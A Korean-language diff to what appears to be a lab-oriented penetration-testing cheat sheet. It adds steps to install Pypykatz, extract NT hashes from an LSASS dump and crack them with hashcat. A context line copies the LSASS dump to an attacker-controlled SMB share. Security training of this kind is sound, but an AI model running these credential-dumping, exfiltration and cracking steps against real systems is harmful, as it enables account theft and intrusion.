@@ -240,9 +240,25 @@ Copy-Item -LiteralPath 'C:\Temp\lsass.dmp' -Destination '\\<칼리IP>\susshare\l
 
 `move`는 전송 후 Windows 원본을 지우고 `Copy-Item`은 남긴다. 둘 다 SMB 전송이다. 이번 실습에서 두 명령의 성공 여부가 달랐던 원인은 확인되지 않았다.
 
+### Pypykatz 설치 — Pwnbox
+
+Pypykatz는 덤프를 분석할 Pwnbox에 설치한다. 배포판에 패키지가 있으면 다음 명령을 사용한다.
+
+```bash
+sudo apt update
+sudo apt install python3-pypykatz
+```
+
+패키지 대신 Python 가상환경에 설치하는 방법도 있다. 시스템 Python과 분리되어 설치되며, 아래 분석 명령에서 가상환경의 `pypykatz` 경로를 사용한다.
+
+```bash
+python3 -m venv ~/pypykatz-venv
+~/pypykatz-venv/bin/python -m pip install pypykatz
+```
+
 ### 덤프 분석 — Pypykatz
 
-Pwnbox에서 전송한 파일명에 맞춰 명령을 실행한다. 작업 관리자 덤프는 `lsass.DMP`, 위 명령행 덤프는 `lsass.dmp`다.
+Pwnbox에서 전송한 파일명에 맞춰 명령을 실행한다. 작업 관리자 덤프는 `lsass.DMP`, 위 명령행 덤프는 `lsass.dmp`다. 아래 첫 명령은 배포판 패키지로 설치했을 때의 예시다.
 
 ```bash
 # Pwnbox: 전송한 파일명에 맞춰 실행
@@ -252,13 +268,30 @@ pypykatz lsa minidump lsass.dmp
 pypykatz lsa minidump lsass.dmp --json   # JSON 출력
 ```
 
+가상환경에 설치했다면 같은 폴더에서 다음 명령을 사용한다.
+
+```bash
+~/pypykatz-venv/bin/pypykatz lsa minidump lsass.DMP
+```
+
 ### NT 해시 크래킹 — Hashcat
 
-Pypykatz 출력의 `MSV` → `NT`가 NT 해시다. 평문 비밀번호가 필요하면 이 값을 Hashcat 모드 `1000`으로 크래킹한다. 자세한 사용법은 [Hashcat](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/password-cracking/hashcat.md)을 참고한다.
+Pypykatz 출력의 `MSV` → `NT`가 NT 해시다. 32자리 16진수 값만 사용하며 사용자 이름, `SHA1` 값, `lsass.DMP` 파일을 Hashcat에 넣지 않는다. 해시 하나를 직접 입력할 수 있다.
 
 ```bash
 hashcat -m 1000 '<NT_HASH>' /usr/share/wordlists/rockyou.txt
 ```
+
+해시를 파일로 저장해 크래킹하려면 다음 순서로 실행한다. `<NT_HASH>`를 실제 `NT` 값으로 바꾸고, 여러 해시라면 한 줄에 하나씩 저장한다.
+
+```bash
+printf '%s\n' '<NT_HASH>' > ntlm.hash
+cat ntlm.hash
+hashcat -m 1000 -a 0 ntlm.hash /usr/share/wordlists/rockyou.txt
+hashcat -m 1000 ntlm.hash --show
+```
+
+`-m 1000`은 NTLM/NT 해시, `-a 0`은 워드리스트 공격이다. `--show`는 크래킹된 결과를 다시 표시한다. `lsadump::cache`의 DCC2는 모드 `2100`, 네트워크에서 캡처한 NetNTLMv2는 모드 `5600`이므로 구분한다. 추가 옵션과 룰은 [Hashcat](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/password-cracking/hashcat.md)과 [Windows/AD 해시 종류](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/password-cracking/hash-types/windows-ad.md)를 참고한다.
 
 ---
 
@@ -356,11 +389,6 @@ Domain            : CORP
 ```
 
 ---
-
-## 흐름
-
-관리자 권한 셸 확보 → privilege::debug → sekurlsa::logonpasswords → 해시/티켓 추출 → PtH / PtT / DCSync → 권한 상승
-
 
 ## 흐름
 
